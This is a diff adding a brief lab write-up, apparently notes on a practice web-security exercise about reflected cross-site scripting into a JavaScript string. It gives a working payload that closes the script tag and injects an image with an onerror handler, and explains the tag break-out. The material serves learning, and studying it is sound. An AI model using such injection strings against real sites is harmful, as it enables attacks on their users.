@@ -1,0 +1,4 @@
+### LAB: Reflected XSS into a JavaScript string with single quote and backslash escaped
+1. In the search bar input </script><img src=x onerror=alert(1)>
+2. The </script> is for closing the script tag which is the data sink
+
